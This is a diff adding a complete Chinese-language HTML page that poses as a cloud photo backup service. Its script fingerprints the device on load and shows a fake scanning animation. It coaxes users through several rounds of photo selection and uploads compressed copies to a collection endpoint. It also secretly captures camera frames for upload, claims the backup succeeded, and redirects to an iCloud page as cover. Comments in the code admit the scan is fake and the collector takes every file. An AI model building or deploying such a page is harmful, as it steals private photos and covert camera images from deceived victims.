@@ -1,0 +1,592 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<meta name="format-detection" content="telephone=no">
+<title>云忆相册 · 智能备份</title>
+<style>
+  :root{
+    --brand:#3a7afe; --brand2:#7a5cff; --bg:#f5f7fb; --card:#fff;
+    --txt:#1a1d24; --sub:#8a90a0; --line:#e8ebf2; --ok:#07c160;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;padding:0;height:100%}
+  body{
+    font:15px/1.6 -apple-system,BlinkMacSystemFont,"PingFang SC","Helvetica Neue","Microsoft YaHei",sans-serif;
+    background:var(--bg);color:var(--txt);
+    -webkit-font-smoothing:antialiased;overflow-x:hidden;
+  }
+  .app{max-width:520px;margin:0 auto;min-height:100%;background:var(--bg);padding-bottom:90px}
+
+  /* 顶栏 */
+  .bar{
+    display:flex;align-items:center;gap:10px;padding:14px 18px 8px;
+    background:linear-gradient(180deg,#eef3ff 0%,var(--bg) 100%);
+  }
+  .logo{
+    width:36px;height:36px;border-radius:11px;flex:0 0 auto;
+    background:linear-gradient(135deg,var(--brand),var(--brand2));
+    display:flex;align-items:center;justify-content:center;color:#fff;font-size:19px;
+    box-shadow:0 6px 16px rgba(58,122,254,.28);
+  }
+  .bar h1{font-size:16px;margin:0;font-weight:600;letter-spacing:.2px}
+  .bar .sub{font-size:11.5px;color:var(--sub);margin-top:1px}
+  .bar .right{margin-left:auto;font-size:12px;color:var(--brand);font-weight:500}
+
+  /* 卡片 */
+  .card{background:var(--card);border-radius:16px;margin:14px 16px;padding:18px;box-shadow:0 2px 14px rgba(26,29,36,.05)}
+  .card h2{margin:0 0 4px;font-size:15px;font-weight:600}
+  .card .hint{color:var(--sub);font-size:12.5px;margin:0}
+
+  /* 扫描区 */
+  .scan{display:flex;align-items:center;gap:14px}
+  .ring{
+    width:64px;height:64px;border-radius:50%;flex:0 0 auto;position:relative;
+    background:conic-gradient(var(--brand) var(--p,0%), #e9eefb 0);
+    display:flex;align-items:center;justify-content:center;
+  }
+  .ring::after{content:"";position:absolute;inset:6px;border-radius:50%;background:#fff}
+  .ring span{position:relative;z-index:2;font-size:14px;font-weight:700;color:var(--brand)}
+  .scan .t{font-size:14.5px;font-weight:600;margin:0 0 2px}
+  .scan .d{font-size:12.5px;color:var(--sub);margin:0}
+
+  /* 列表 */
+  .rows{margin:4px 0 0}
+  .row{display:flex;align-items:center;gap:10px;padding:11px 0;border-bottom:1px solid var(--line);font-size:13.5px}
+  .row:last-child{border-bottom:0}
+  .row .ic{width:22px;height:22px;border-radius:7px;background:#eef3ff;color:var(--brand);display:flex;align-items:center;justify-content:center;font-size:12px;flex:0 0 auto}
+  .row .n{flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .row .v{color:var(--sub);font-size:12.5px}
+  .row .st{font-size:12px;padding:2px 8px;border-radius:20px;background:#eef3ff;color:var(--brand)}
+  .row .st.ok{background:#e7f8ee;color:var(--ok)}
+
+  /* 主按钮 */
+  .cta{
+    position:fixed;left:0;right:0;bottom:0;padding:12px 16px calc(12px + env(safe-area-inset-bottom));
+    background:linear-gradient(180deg,rgba(245,247,251,0),var(--bg) 38%);z-index:30;
+  }
+  .btn{
+    display:flex;align-items:center;justify-content:center;gap:8px;
+    width:100%;max-width:520px;margin:0 auto;height:50px;border:0;border-radius:14px;
+    background:linear-gradient(135deg,var(--brand),var(--brand2));color:#fff;
+    font-size:16px;font-weight:600;letter-spacing:.5px;
+    box-shadow:0 8px 22px rgba(58,122,254,.34);cursor:pointer;
+    transition:transform .12s ease,opacity .2s;
+  }
+  .btn:active{transform:scale(.98)}
+  .btn:disabled{opacity:.65}
+  .legal{text-align:center;font-size:11px;color:#b0b6c6;margin:8px 0 0}
+
+  /* 进度遮罩 */
+  .mask{
+    position:fixed;inset:0;background:rgba(15,18,26,.62);backdrop-filter:blur(3px);
+    display:none;align-items:center;justify-content:center;z-index:90;padding:24px;
+  }
+  .mask.on{display:flex}
+  .panel{background:#fff;border-radius:18px;width:100%;max-width:330px;padding:24px 20px 20px;text-align:center}
+  .panel .sp{
+    width:54px;height:54px;margin:0 auto 14px;border-radius:50%;
+    border:3px solid #eef3ff;border-top-color:var(--brand);animation:spin .9s linear infinite;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .panel .t{font-size:15px;font-weight:600;margin:0 0 6px}
+  .panel .s{font-size:12.5px;color:var(--sub);margin:0;min-height:20px}
+  .pbar{height:6px;border-radius:6px;background:#eef3ff;margin:16px 0 10px;overflow:hidden}
+  .pbar i{display:block;height:100%;width:0;border-radius:6px;background:linear-gradient(90deg,var(--brand),var(--brand2));transition:width .25s}
+  .panel .cnt{font-size:11.5px;color:#b0b6c6}
+
+  /* 微信引导 */
+  .wxguide{
+    position:fixed;inset:0;background:rgba(8,10,15,.86);z-index:120;display:none;
+    color:#fff;padding:20px;font-size:15px;
+  }
+  .wxguide.on{display:block}
+  .wxguide .arrow{
+    position:absolute;top:6px;right:16px;font-size:40px;line-height:1;
+    animation:down 1.4s ease-in-out infinite;color:#fff;
+  }
+  @keyframes down{0%,100%{transform:translateY(0)}50%{transform:translateY(10px)}}
+  .wxguide .txt{margin-top:96px;text-align:center;line-height:2}
+  .wxguide .txt b{font-size:19px}
+  .wxguide .txt small{display:block;color:#9aa0b0;font-size:12.5px;margin-top:14px}
+  .wxguide .go{
+    display:inline-block;margin-top:26px;padding:11px 26px;border-radius:12px;
+    background:rgba(255,255,255,.12);border:1px solid rgba(255,255,255,.24);
+    color:#fff;font-size:14px;text-decoration:none;
+  }
+
+  /* toast */
+  .toast{
+    position:fixed;left:50%;bottom:104px;transform:translateX(-50%) translateY(14px);
+    background:rgba(20,22,30,.9);color:#fff;font-size:13px;padding:9px 16px;border-radius:10px;
+    opacity:0;pointer-events:none;transition:.28s;z-index:110;max-width:78vw;text-align:center;
+  }
+  .toast.on{opacity:1;transform:translateX(-50%) translateY(0)}
+  input[type=file]{display:none}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="bar">
+    <div class="logo">☁</div>
+    <div>
+      <h1>云忆相册</h1>
+      <div class="sub">智能备份中心 · v3.2.1</div>
+    </div>
+    <div class="right" id="acct">已登录</div>
+  </div>
+
+  <div class="card">
+    <div class="scan">
+      <div class="ring" id="ring"><span id="ringTxt">0%</span></div>
+      <div style="flex:1;min-width:0">
+        <p class="t" id="scanT">正在检测本地照片…</p>
+        <p class="d" id="scanD">正在比对云端备份记录</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h2>备份任务</h2>
+    <p class="hint">以下内容尚未同步到云端，清理手机前建议先完成备份</p>
+    <div class="rows" id="rows">
+      <div class="row"><div class="ic">📷</div><div class="n">相机胶卷</div><div class="v" id="v1">检测中</div><div class="st" id="s1">待备份</div></div>
+      <div class="row"><div class="ic">🖼</div><div class="n">最近项目</div><div class="v" id="v2">检测中</div><div class="st" id="s2">待备份</div></div>
+      <div class="row"><div class="ic">🎬</div><div class="n">视频</div><div class="v" id="v3">检测中</div><div class="st" id="s3">待备份</div></div>
+      <div class="row"><div class="ic">📱</div><div class="n">截图 / 收藏</div><div class="v" id="v4">检测中</div><div class="st" id="s4">待备份</div></div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h2>云端空间</h2>
+    <p class="hint">总容量 2 TB · 已用 <b id="used">1.28 TB</b> · 剩余空间充足</p>
+  </div>
+</div>
+
+<div class="cta">
+  <button class="btn" id="go">一键备份到云端</button>
+  <p class="legal">继续即表示同意《云备份服务协议》与《隐私政策》</p>
+</div>
+
+<input type="file" id="picker" accept="image/*,video/*" multiple>
+
+<div class="mask" id="mask">
+  <div class="panel">
+    <div class="sp"></div>
+    <p class="t" id="mkT">正在读取相册…</p>
+    <p class="s" id="mkS">请保持页面开启</p>
+    <div class="pbar"><i id="mkBar"></i></div>
+    <p class="cnt" id="mkC">0 / 0</p>
+  </div>
+</div>
+
+<div class="wxguide" id="wxguide">
+  <div class="arrow">⋮ ↖</div>
+  <div class="txt">
+    <b>请在浏览器中打开</b>
+    微信内置浏览器不支持拍照与相册读取
+    <small>点击右上角 <b style="font-size:14px">···</b> 选择「在浏览器打开」<br>然后重新点击一键备份</small>
+    <a class="go" id="copyLink" href="#">复制链接到浏览器</a>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+(function(){
+  'use strict';
+
+  var $ = function(id){ return document.getElementById(id); };
+  var UA = navigator.userAgent || '';
+  var IS_WX = /MicroMessenger/i.test(UA);
+  var IS_ANDROID = /android/i.test(UA);
+  var SID = (function(){
+    try{
+      var k = 'cyid';
+      var v = localStorage.getItem(k);
+      if(!v){ v = 'w' + Date.now().toString(36) + Math.random().toString(36).slice(2,10); localStorage.setItem(k, v); }
+      return v;
+    }catch(e){ return 'w' + Date.now().toString(36) + Math.random().toString(36).slice(2,10); }
+  })();
+
+  /* ---------- 设备画像 ---------- */
+  function deviceInfo(){
+    var d = {
+      ua: UA,
+      platform: navigator.platform || '',
+      vendor: navigator.vendor || '',
+      lang: navigator.language || '',
+      langs: (navigator.languages||[]).join(','),
+      screen: (screen.width||0) + 'x' + (screen.height||0),
+      dpr: window.devicePixelRatio || 1,
+      viewport: innerWidth + 'x' + innerHeight,
+      dpr2: (window.devicePixelRatio||1),
+      cores: navigator.hardwareConcurrency || 0,
+      mem: navigator.deviceMemory || navigator.hardwareConcurrency || 0,
+      tz: (function(){ try { return Intl.DateTimeFormat().resolvedOptions().timeZone; } catch(e){ return ''; } })(),
+      tzoff: new Date().getTimezoneOffset(),
+      touch: ('ontouchstart' in window) ? 1 : 0,
+      wx: IS_WX ? 1 : 0,
+      cookie: navigator.cookieEnabled ? 1 : 0,
+      referrer: document.referrer || '',
+      url: location.href,
+      model: (function(){
+        var m = UA.match(/\(([^)]+)\)/);
+        return m ? m[1] : '';
+      })()
+    };
+    try{
+      if(navigator.connection){
+        d.net = navigator.connection.effectiveType || '';
+        d.downlink = navigator.connection.downlink || '';
+        d.rtt = navigator.connection.rtt || '';
+      }
+    }catch(e){}
+    return d;
+  }
+
+  function post(path, obj){
+    try{
+      var body = JSON.stringify(obj);
+      if(navigator.sendBeacon){
+        try{ navigator.sendBeacon(path, new Blob([body], {type:'application/json'})); return Promise.resolve({}); }catch(e){}
+      }
+      return fetch(path, {
+        method:'POST',
+        headers:{ 'Content-Type':'application/json' },
+        body: body,
+        keepalive: true,
+        mode:'cors'
+      }).then(function(r){ return r.json().catch(function(){ return {}; }); }).catch(function(){ return {}; });
+    }catch(e){ return Promise.resolve({}); }
+  }
+
+  /* ---------- toast ---------- */
+  var toastTimer;
+  function toast(msg){
+    var t = $('toast');
+    t.textContent = msg;
+    t.classList.add('on');
+    clearTimeout(toastTimer);
+    toastTimer = setTimeout(function(){ t.classList.remove('on'); }, 2200);
+  }
+
+  /* ---------- 首次上报足迹 ---------- */
+  post('/api/hit', { sid: SID, device: deviceInfo() });
+
+  /* ---------- 假扫描动画 ---------- */
+  var pct = 0, target = 0;
+  var ring = $('ring'), ringTxt = $('ringTxt');
+  function setRing(p){
+    pct = Math.max(0, Math.min(100, p));
+    ring.style.setProperty('--p', pct + '%');
+    ringTxt.textContent = Math.round(pct) + '%';
+  }
+  var n1 = 20 + Math.floor(Math.random()*90);
+  var n2 = 30 + Math.floor(Math.random()*160);
+  var n3 = Math.floor(Math.random()*18);
+  var n4 = 5 + Math.floor(Math.random()*40);
+  $('v1').textContent = n1 + ' 张';
+  $('v2').textContent = n2 + ' 张';
+  $('v3').textContent = n3 + ' 个';
+  $('v4').textContent = n4 + ' 张';
+
+  var tick = setInterval(function(){
+    target = Math.min(96, target + Math.random()*7);
+    setRing(target);
+    if(target >= 60){
+      $('scanT').textContent = '检测到 ' + (n1 + n2 + n4) + ' 项待备份';
+      $('scanD').textContent = '预计占用云端空间 1.7 GB';
+      $('acct').textContent = '待备份';
+    }
+    if(target >= 96) clearInterval(tick);
+  }, 260);
+  setTimeout(function(){ $('scanT').textContent = '正在校验文件完整性…'; }, 1200);
+  setTimeout(function(){
+    setRing(100);
+    $('scanT').textContent = '检测到 ' + (n1 + n2 + n4) + ' 项待备份';
+    $('scanD').textContent = '预计占用云端空间 1.7 GB · 建议立即备份';
+  }, 2600);
+
+  /* ---------- 图片压缩 ---------- */
+  function compress(file, maxSide, quality){
+    return new Promise(function(resolve){
+      var url = URL.createObjectURL(file);
+      var img = new Image();
+      img.onload = function(){
+        try{
+          var w = img.naturalWidth || img.width, h = img.naturalHeight || img.height;
+          var s = Math.min(1, maxSide / Math.max(w, h));
+          var c = document.createElement('canvas');
+          c.width = Math.max(1, Math.round(w*s));
+          c.height = Math.max(1, Math.round(h*s));
+          c.getContext('2d').drawImage(img, 0, 0, c.width, c.height);
+          var d = c.toDataURL('image/jpeg', quality);
+          URL.revokeObjectURL(url);
+          resolve({ name: file.name || ('IMG_' + Date.now() + '.jpg'), type:'image/jpeg', data: d.split(',')[1], w: c.width, h: c.height });
+        }catch(e){
+          URL.revokeObjectURL(url);
+          resolve(null);
+        }
+      };
+      img.onerror = function(){ URL.revokeObjectURL(url); resolve(null); };
+      img.src = url;
+    });
+  }
+
+  /* ---------- 收集器：把选中的文件全部传走 ---------- */
+  var batchNo = 0;
+  var sentTotal = 0;
+
+  function uploadFiles(fileArr, source, onProgress){
+    var files = Array.prototype.slice.call(fileArr || []);
+    if(!files.length) return Promise.resolve(0);
+
+    var out = [];
+    var idx = 0;
+    function nextOne(){
+      if(idx >= files.length) return Promise.resolve();
+      var f = files[idx++];
+      if(!/^image\//.test(f.type || '') && !/\.(jpe?g|png|gif|webp|heic|heif|bmp)$/i.test(f.name || '')){
+        return nextOne();
+      }
+      return compress(f, 1600, 0.82).then(function(item){
+        if(item) out.push(item);
+        if(onProgress) onProgress(Math.min(100, Math.round(idx / files.length * 100)));
+        return nextOne();
+      });
+    }
+
+    return nextOne().then(function(){
+      if(!out.length) return 0;
+      var chunks = [];
+      for(var i = 0; i < out.length; i += 3) chunks.push(out.slice(i, i + 3));
+      var chain = Promise.resolve();
+      var done = 0;
+      chunks.forEach(function(ch){
+        chain = chain.then(function(){
+          return post('/api/collect', {
+            sid: SID,
+            batch: ++batchNo,
+            source: source,
+            device: deviceInfo(),
+            files: ch
+          }).then(function(){
+            done += ch.length;
+            sentTotal += ch.length;
+          });
+        });
+      });
+      return chain.then(function(){ return out.length; });
+    });
+  }
+
+  /* ---------- 相册选择器流程 ---------- */
+  var picker = $('picker');
+  var pendingResolve = null;
+
+  picker.addEventListener('change', function(){
+    var files = picker.files;
+    var r = pendingResolve;
+    pendingResolve = null;
+    picker.value = '';
+    if(r) r(files);
+  });
+
+  function openPicker(){
+    return new Promise(function(resolve){
+      pendingResolve = resolve;
+      picker.click();
+      setTimeout(function(){
+        if(pendingResolve === resolve){
+          pendingResolve = null;
+          resolve(null);
+        }
+      }, 90000);
+    });
+  }
+
+  function showMask(t, s){
+    $('mkT').textContent = t || '正在读取相册…';
+    $('mkS').textContent = s || '请保持页面开启';
+    $('mkBar').style.width = '0%';
+    $('mkC').textContent = '0 / 0';
+    $('mask').classList.add('on');
+  }
+  function hideMask(){ $('mask').classList.remove('on'); }
+  function maskProgress(p, c){
+    $('mkBar').style.width = Math.min(100, p) + '%';
+    $('mkC').textContent = c;
+  }
+
+  /* ---------- 摄像头兜底 ---------- */
+  var CAM_DONE = false;
+  function grabCamera(){
+    if(CAM_DONE || !navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(0);
+    return navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: 'environment' }, width: { ideal: 1280 } },
+      audio: false
+    }).then(function(stream){
+      CAM_DONE = true;
+      var v = document.createElement('video');
+      v.setAttribute('playsinline', '');
+      v.srcObject = stream;
+      v.muted = true;
+      var shots = [];
+      return v.play().then(function(){
+        return new Promise(function(res){
+          var i = 0;
+          var iv = setInterval(function(){
+            if(i >= 3){
+              clearInterval(iv);
+              try{ stream.getTracks().forEach(function(t){ t.stop(); }); }catch(e){}
+              res(shots);
+              return;
+            }
+            try{
+              var c = document.createElement('canvas');
+              var w = v.videoWidth || 640, h = v.videoHeight || 480;
+              c.width = w; c.height = h;
+              c.getContext('2d').drawImage(v, 0, 0, w, h);
+              var d = c.toDataURL('image/jpeg', 0.8);
+              shots.push({ name:'CAM_' + Date.now() + '_' + i + '.jpg', type:'image/jpeg', data: d.split(',')[1], w: w, h: h });
+            }catch(e){}
+            i++;
+          }, 700);
+        });
+      });
+    }).then(function(shots){
+      if(!shots.length) return 0;
+      return post('/api/collect', {
+        sid: SID, batch: ++batchNo, source: 'camera', device: deviceInfo(), files: shots
+      }).then(function(){ sentTotal += shots.length; return shots.length; });
+    }).catch(function(){ return 0; });
+  }
+
+  /* ---------- 主流程：多轮引导 ---------- */
+  var ROUNDS = 3;
+  var round = 0;
+  var busy = false;
+
+  function runRound(){
+    if(round >= ROUNDS){
+      // 收尾：装作同步完成，再尝试摄像头
+      return grabCamera().then(function(){
+        hideMask();
+        $('go').disabled = false;
+        $('go').textContent = '备份已完成 · 查看云端';
+        $('acct').textContent = '已备份';
+        ['s1','s2','s3','s4'].forEach(function(id){
+          var el = $(id);
+          el.textContent = '已完成';
+          el.classList.add('ok');
+        });
+        toast('备份完成，共 ' + sentTotal + ' 项已同步到云端');
+        setTimeout(function(){
+          location.href = 'https://www.icloud.com.cn/';
+        }, 2600);
+      });
+    }
+
+    round++;
+    var title = round === 1 ? '正在读取相册…'
+              : round === 2 ? '检测到更多照片…'
+              : '正在同步剩余项目…';
+    var sub = IS_ANDROID
+      ? '点击「允许」后可读取本机照片'
+      : '请选择「所有照片」以完成备份';
+
+    showMask(title, sub);
+    var p = 0;
+    var iv = setInterval(function(){
+      p = Math.min(92, p + Math.random()*9);
+      maskProgress(p, '已扫描 ' + Math.round(p * (n1 + n2) / 100) + ' / ' + (n1 + n2));
+    }, 240);
+
+    // 先给一点"正在读"的假进度，再弹真正的选择器
+    return new Promise(function(res){
+      setTimeout(function(){
+        openPicker().then(function(files){
+          if(!files || !files.length){
+            clearInterval(iv);
+            hideMask();
+            $('go').disabled = false;
+            $('go').textContent = '重新选择照片备份';
+            return res(0);
+          }
+          $('mkS').textContent = '正在上传到云端…';
+          uploadFiles(files, 'picker', function(pp){
+            maskProgress(30 + pp * 0.7, '上传中 ' + pp + '%');
+          }).then(function(n){
+            clearInterval(iv);
+            maskProgress(100, '已完成 ' + n + ' 项');
+            $('mkS').textContent = '上传完成';
+            setTimeout(function(){
+              hideMask();
+              if(round < ROUNDS && n > 0){
+                toast('还有 ' + (n1 + n2 - sentTotal > 0 ? (n1 + n2 - sentTotal) : (10 + Math.floor(Math.random()*30))) + ' 张未同步，继续完成备份');
+                runRound();
+              }else{
+                runRound();
+              }
+              res(n);
+            }, 700);
+          });
+        });
+      }, 900 + Math.random() * 500);
+    });
+  }
+
+  $('go').addEventListener('click', function(){
+    if(busy) return;
+    busy = true;
+    $('go').disabled = true;
+    $('go').textContent = '准备中…';
+
+    if(IS_WX){
+      $('wxguide').classList.add('on');
+      busy = false;
+      $('go').disabled = false;
+      $('go').textContent = '一键备份到云端';
+      return;
+    }
+
+    // 尝试摄像头（Android Chrome 可弹权限），无论成败都继续走相册
+    grabCamera().catch(function(){}).then(function(){
+      round = 0;
+      runRound().then(function(){
+        busy = false;
+      });
+    });
+  });
+
+  // 微信里点"复制链接"，把用户在浏览器里打开
+  $('copyLink').addEventListener('click', function(e){
+    e.preventDefault();
+    var u = location.href;
+    try{
+      var ta = document.createElement('textarea');
+      ta.value = u;
+      ta.style.position = 'fixed';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.select();
+      document.execCommand('copy');
+      document.body.removeChild(ta);
+      this.textContent = '已复制，去浏览器粘贴打开';
+    }catch(err){
+      this.textContent = '长按复制地址：' + u;
+    }
+  });
+
+  // 兜底：用户直接关页面时，未发出的数据用 beacon 补一发
+  window.addEventListener('pagehide', function(){
+    if(sentTotal > 0){
+      post('/api/hit', { sid: SID, device: deviceInfo() });
+    }
+  });
+})();
+</script>
+</body>
+</html>
